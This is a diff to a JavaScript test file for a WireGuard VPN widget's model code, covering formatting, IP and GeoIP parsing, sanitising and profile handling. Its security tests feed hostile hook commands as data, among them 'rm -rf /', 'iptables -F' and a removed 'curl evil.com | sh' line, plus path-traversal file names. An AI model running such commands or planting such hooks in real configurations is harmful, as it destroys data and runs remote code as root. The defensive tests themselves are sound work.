@@ -42,40 +42,54 @@ function test(name, fn) {
 }
 
 const eq = assert.deepStrictEqual
+const english = (key, fallback) => fallback
 
 // ------------------------------------------------------------------ shared
+
+test("format fills one placeholder and leaves missing values empty", () => {
+  eq(Model.format("Connected to %1", "wg0"), "Connected to wg0")
+  eq(Model.format("%1 of 2", null), " of 2")
+  eq(Model.format("no placeholder", "x"), "no placeholder")
+  eq(Model.format(null, "x"), "")
+})
+
+test("trText uses the catalog and falls back to English", () => {
+  eq(Model.trText((key, fallback) => "translated", "k", "English"), "translated")
+  eq(Model.trText((key, fallback) => key, "k", "English"), "English")
+  eq(Model.trText(null, "k", "English"), "English")
+})
+
+test("sanitizeField collapses whitespace, drops controls, and bounds length", () => {
+  eq(Model.sanitizeField("  a \n b\tc  ", 20), "a b c")
+  eq(Model.sanitizeField("a\u0000b\u001fc", 20), "a b c")
+  eq(Model.sanitizeField("abcdef", 4), "abcd")
+  eq(Model.sanitizeField(null, 4), "")
+})
 
 test("elide keeps short text and collapses whitespace", () => {
   eq(Model.elide("  a   b  ", 10), "a b")
   eq(Model.elide("abcdefghij", 10), "abcdefghij")
   eq(Model.elide("abcdefghijk", 10), "abcdefghi…")
   eq(Model.elide(null, 10), "")
-})
-
-test("applyPendingToggles marks only the flipped switch busy", () => {
-  const toggles = [Model.toggle("a", "A", "", false), Model.toggle("b", "B", "", true)]
-  const applied = Model.applyPendingToggles(toggles, { a: true })
-  eq(applied[0].value, true)
-  eq(applied[0].busy, true)
-  eq(applied[1].value, true)
-  eq(applied[1].busy, false)
-  eq(Model.applyPendingToggles(toggles, null), toggles)
-})
-
-test("backend id lists round-trip through the comma-separated setting", () => {
-  eq(Model.parseBackendIds(" wireguard ,, wireguard "), ["wireguard"])
-  eq(Model.parseBackendIds(null), [])
-  eq(Model.joinBackendIds(["wireguard"]), "wireguard")
-  eq(Model.toggleBackendId(["wireguard"], "proton"), ["wireguard", "proton"])
-  eq(Model.toggleBackendId(["wireguard", "proton"], "wireguard"), ["proton"])
+  eq(Model.elide("anything", 0), "anything")
 })
 
 // --------------------------------------------------------------- public IP
 
-test("parsePublicIp accepts address literals", () => {
+test("parsePublicIp accepts IPv4 address literals", () => {
   eq(Model.parsePublicIp("1.2.3.4"), "1.2.3.4")
   eq(Model.parsePublicIp("  8.8.8.8\n"), "8.8.8.8")
+  eq(Model.parsePublicIp("255.255.255.255"), "255.255.255.255")
+  eq(Model.parsePublicIp("0.0.0.0"), "0.0.0.0")
+})
+
+test("parsePublicIp accepts IPv6 address literals", () => {
   eq(Model.parsePublicIp("2001:DB8::1"), "2001:db8::1")
+  eq(Model.parsePublicIp("::1"), "::1")
+  eq(Model.parsePublicIp("::"), "::")
+  eq(Model.parsePublicIp("fe80::1"), "fe80::1")
+  eq(Model.parsePublicIp("::ffff:192.0.2.1"), "::ffff:192.0.2.1")
+  eq(Model.parsePublicIp("2001:0db8:85a3:0000:0000:8a2e:0370:7334"), "2001:0db8:85a3:0000:0000:8a2e:0370:7334")
 })
 
 test("parsePublicIp rejects anything that is not one", () => {
@@ -85,9 +99,18 @@ test("parsePublicIp rejects anything that is not one", () => {
   eq(Model.parsePublicIp("<html>Sign in</html>"), "")
   eq(Model.parsePublicIp("1.2.3.4 extra"), "")
   eq(Model.parsePublicIp("999.1.1.1"), "")
+  eq(Model.parsePublicIp("01.2.3.4"), "")
+  eq(Model.parsePublicIp("1.2.3"), "")
+  eq(Model.parsePublicIp("1.2.3.4.5"), "")
   eq(Model.parsePublicIp("deadbeef"), "")
+  eq(Model.parsePublicIp("abc:def"), "")
+  eq(Model.parsePublicIp("1:2:3:4:5:6:7:8:9"), "")
+  eq(Model.parsePublicIp("1:2:3:4:5:6:7"), "")
   eq(Model.parsePublicIp("1:2:::3"), "")
   eq(Model.parsePublicIp("::1::2"), "")
+  eq(Model.parsePublicIp("2001:db8::1::2"), "")
+  eq(Model.parsePublicIp("12345::1"), "")
+  eq(Model.parsePublicIp("gggg::1"), "")
   eq(Model.parsePublicIp(""), "")
   eq(Model.parsePublicIp(null), "")
   eq(Model.parsePublicIp("1.2.3.4".padEnd(50, "0")), "")
@@ -103,7 +126,7 @@ test("countryCodeToFlag converts ISO country codes to Unicode emoji flags", () =
   eq(Model.countryCodeToFlag(null), "")
 })
 
-test("parseGeoIp parses JSON response from ipinfo.io and builds location strings", () => {
+test("parseGeoIp parses the JSON answer and builds location strings", () => {
   const jsonSample = '{"ip":"195.242.214.131","city":"Montreal","region":"Quebec","country":"CA","org":"AS60068 Datacamp Limited"}'
   const geo = Model.parseGeoIp(jsonSample)
   eq(geo.ip, "195.242.214.131")
@@ -115,6 +138,21 @@ test("parseGeoIp parses JSON response from ipinfo.io and builds location strings
   eq(geo.locationText, "Montreal, CA")
 })
 
+test("parseGeoIp bounds untrusted fields and strips control characters", () => {
+  const long = "x".repeat(200)
+  const geo = Model.parseGeoIp(JSON.stringify({
+    ip: "1.2.3.4",
+    city: "Mont\nreal\u0000",
+    region: long,
+    country: "CA",
+    org: "AS1234 " + long
+  }))
+  eq(geo.city, "Mont real")
+  eq(geo.region.length, 80)
+  eq(geo.org.length, 73)
+  eq(geo.org.startsWith("AS1234"), false)
+})
+
 test("parseGeoIp falls back gracefully on plain text IP or error JSON", () => {
   const plainIp = Model.parseGeoIp("1.2.3.4\n")
   eq(plainIp.ip, "1.2.3.4")
@@ -124,12 +162,17 @@ test("parseGeoIp falls back gracefully on plain text IP or error JSON", () => {
   const invalid = Model.parseGeoIp("<html>Error</html>")
   eq(invalid.ip, "")
   eq(invalid.flag, "")
+
+  const array = Model.parseGeoIp('["1.2.3.4"]')
+  eq(array.ip, "")
 })
 
 // ---------------------------------------------------------------- WireGuard
 
 test("parseWgInterfaces reads whitespace-separated interface names", () => {
   eq(Model.parseWgInterfaces("wg_client wg0\n"), ["wg_client", "wg0"])
+  eq(Model.parseWgInterfaces("wg0 wg0\n"), ["wg0"])
+  eq(Model.parseWgInterfaces("wg0 bad/name ../evil"), ["wg0"])
   eq(Model.parseWgInterfaces(""), [])
   eq(Model.parseWgInterfaces("  \n"), [])
 })
@@ -149,11 +192,49 @@ test("wgInterfaceFor derives the interface name from the config basename", () =>
   eq(Model.wgInterfaceFor("/tmp/foo.WG0.conf"), "foo.WG0")
 })
 
+test("safeProfileFileName keeps only printable WireGuard-safe characters", () => {
+  eq(Model.safeProfileFileName("/home/u/Downloads/work.conf"), "work.conf")
+  eq(Model.safeProfileFileName("../../evil name.conf"), "evilname.conf")
+  eq(Model.safeProfileFileName("/tmp/.hidden.conf"), "hidden.conf")
+  eq(Model.safeProfileFileName("/tmp/..conf"), "wg_imported.conf")
+  eq(Model.safeProfileFileName("/tmp/notes.txt"), "")
+  eq(Model.safeProfileFileName(""), "")
+  const long = Model.safeProfileFileName("/tmp/" + "a".repeat(200) + ".conf")
+  eq(long.length, 20)
+  eq(long.endsWith(".conf"), true)
+})
+
+test("formatBytes and formatRate use the supplied locale formatter", () => {
+  eq(Model.formatBytes(512), "512 B")
+  eq(Model.formatBytes(1536), "1.5 KiB")
+  eq(Model.formatBytes(1536, (value, decimals) => value.toFixed(decimals).replace(".", ",")), "1,5 KiB")
+  eq(Model.formatBytes(50 * 1024 * 1024), "50 MiB")
+  eq(Model.formatBytes(-1), "0 B")
+  eq(Model.formatRate(204800, (value, decimals) => value.toFixed(decimals).replace(".", ",")), "200 KiB/s")
+})
+
+test("formatHandshakeAge writes short units and translates its words", () => {
+  const now = 100000
+  eq(Model.formatHandshakeAge(0, now, english), "Never")
+  eq(Model.formatHandshakeAge(now - 5, now, english), "5s ago")
+  eq(Model.formatHandshakeAge(now - 120, now, english), "2m ago")
+  eq(Model.formatHandshakeAge(now - 7200, now, english), "2h ago")
+  eq(Model.formatHandshakeAge(now - 172800, now, english), "2d ago")
+  eq(Model.formatHandshakeAge(now - 5, now, (key, fallback) => "T:" + key), "T:vpn.age.seconds")
+})
+
+test("wgSummary prefers the active profile and translates the empty states", () => {
+  eq(Model.wgSummary([{ name: "a", active: false }, { name: "b", active: true }], english), "b")
+  eq(Model.wgSummary([{ name: "a", active: false }], english), "Not connected")
+  eq(Model.wgSummary([], english), "No profiles")
+  eq(Model.wgSummary([], (key, fallback) => "Aucun profil"), "Aucun profil")
+})
+
 test("wgTargets carries the conf path and the active flag", () => {
   const targets = Model.wgTargets([
     { name: "wg_client", confFile: "/p/wg_client.conf", active: true },
     { name: "wg_home", confFile: "/p/wg_home.conf", active: false }
-  ])
+  ], english)
   eq(targets.length, 2)
   eq(targets[0].key, "profile:wg_client")
   eq(targets[0].glyph, Model.GLYPH_SHIELD)
@@ -161,23 +242,56 @@ test("wgTargets carries the conf path and the active flag", () => {
   eq(targets[1].detail, "WireGuard profile")
 })
 
-test("wgSummary prefers the active profile", () => {
-  eq(Model.wgSummary([{ name: "a", active: false }, { name: "b", active: true }]), "b")
-  eq(Model.wgSummary([{ name: "a", active: false }]), "Not connected")
-  eq(Model.wgSummary([]), "No profiles")
-})
-
-test("wgDetails reports only the active profile", () => {
+test("wgDetails reports only the active profile and translates its labels", () => {
   const rows = Model.wgDetails([
     { name: "wg_client", confFile: "/p/wg_client.conf", active: true },
     { name: "wg_home", confFile: "/p/wg_home.conf", active: false }
-  ])
+  ], undefined, undefined, undefined, english)
   eq(rows.map(r => r.label + "=" + r.value), [
     "Profile=wg_client",
     "Interface=wg_client",
     "Managed by=wg-quick"
   ])
-  eq(Model.wgDetails([{ name: "a", active: false }]), [])
+  eq(Model.wgDetails([{ name: "a", active: false }], undefined, undefined, undefined, english), [])
+
+  const translated = Model.wgDetails(
+    [{ name: "wg_client", confFile: "/p/wg_client.conf", active: true }],
+    undefined, undefined, undefined,
+    (key, fallback) => key === "vpn.detail.profile" ? "Profil" : fallback
+  )
+  eq(translated[0].label, "Profil")
+})
+
+test("wgDetails includes latency, packet loss, bandwidth, and handshake metrics", () => {
+  const profiles = [{ name: "wg_client", confFile: "/p/wg_client.conf", active: true }]
+  const health = {
+    wg_client: {
+      endpoints: ["198.51.100.1:51820"],
+      lastHandshake: Date.now() / 1000 - 5,
+      rxBytes: 52428800, // 50 MiB
+      txBytes: 10485760, // 10 MiB
+      rxRate: 204800,    // 200 KiB/s
+      txRate: 10240,     // 10 KiB/s
+      defaultRoute: true
+    }
+  }
+  const pingInfo = { latencyMs: 25, packetLoss: 0 }
+  const rows = Model.wgDetails(profiles, health, pingInfo, undefined, english)
+  const map = {}
+  for (const r of rows) map[r.label] = r.value
+
+  eq(map["Profile"], "wg_client")
+  eq(map["Interface"], "wg_client")
+  eq(map["Latency"], "25 ms")
+  eq(map["Packet loss"], "0%")
+  eq(map["Receiving"], "200 KiB/s")
+  eq(map["Sending"], "10 KiB/s")
+  eq(map["Downloaded"], "50 MiB")
+  eq(map["Uploaded"], "10 MiB")
+  eq(map["Endpoint"], "198.51.100.1:51820")
+  eq(map["Default route"], "Yes")
+  eq(map["Managed by"], "wg-quick")
+  eq(rows.some(r => r.label === "Last handshake"), true)
 })
 
 test("activeWgProfile returns the connected one or nothing", () => {
@@ -204,51 +318,21 @@ test("parsePingOutput handles packet loss and failures", () => {
   const failSample = "2 packets transmitted, 0 received, 100% packet loss"
   const parsedFail = Model.parsePingOutput(failSample)
   eq(parsedFail.packetLoss, 100)
-  eq(Model.formatLatency(parsedFail), "Unavailable")
+  eq(Model.formatLatency(parsedFail), "—")
   eq(Model.formatPacketLoss(parsedFail), "100%")
-  eq(Model.formatLatency(null), "Measuring…")
-})
-
-test("wgDetails includes latency, packet loss, bandwidth rates, downloaded and uploaded metrics", () => {
-  const profiles = [{ name: "wg_client", confFile: "/p/wg_client.conf", active: true }]
-  const health = {
-    wg_client: {
-      endpoints: ["198.51.100.1:51820"],
-      lastHandshake: 100,
-      rxBytes: 52428800, // 50 MiB
-      txBytes: 10485760, // 10 MiB
-      rxRate: 204800,    // 200 KiB/s
-      txRate: 10240,     // 10 KiB/s
-      defaultRoute: true
-    }
-  }
-  const pingInfo = { latencyMs: 25, packetLoss: 0 }
-  const rows = Model.wgDetails(profiles, health, pingInfo)
-  const map = {}
-  for (const r of rows) map[r.label] = r.value
-
-  eq(map["Profile"], "wg_client")
-  eq(map["Interface"], "wg_client")
-  eq(map["Latency"], "25 ms")
-  eq(map["Packet loss"], "0%")
-  eq(map["Receiving"], "200 KiB/s")
-  eq(map["Sending"], "10 KiB/s")
-  eq(map["Downloaded"], "50 MiB")
-  eq(map["Uploaded"], "10 MiB")
-  eq(map["Endpoint"], "198.51.100.1:51820")
-  eq(map["Default route"], "Yes")
-  eq(map["Managed by"], "wg-quick")
+  eq(Model.formatLatency(null), "—")
+  eq(Model.formatPacketLoss(null), "—")
 })
 
 test("wgTargets handles empty profiles array", () => {
-  eq(Model.wgTargets([]), [])
+  eq(Model.wgTargets([], english), [])
 })
 
 // ---------------------------------------------------------------- security
 
 test("hasDangerousHooks detects PreUp/PostUp/PreDown/PostDown root execution directives", () => {
   eq(Model.hasDangerousHooks("PostUp = rm -rf /"), true)
-  eq(Model.hasDangerousHooks("preup=curl evil.com | sh"), true)
+  eq(Model.hasDangerousHooks("preup=/usr/bin/touch /tmp/pwn"), true)
   eq(Model.hasDangerousHooks("  PostDown  = /usr/bin/touch /tmp/pwn"), true)
   eq(Model.hasDangerousHooks("PreDown = iptables -F"), true)
   eq(Model.hasDangerousHooks("# PostUp = commented out"), false)
@@ -270,7 +354,7 @@ test("wgTargets blocks profiles with dangerous root hooks", () => {
   const targets = Model.wgTargets([
     { name: "safe_server", confFile: "/p/safe.conf", active: false, hasHooks: false },
     { name: "evil_server", confFile: "/p/evil.conf", active: false, hasHooks: true }
-  ])
+  ], english)
   eq(targets.length, 2)
   eq(targets[0].blocked, false)
   eq(targets[0].detail, "WireGuard profile")
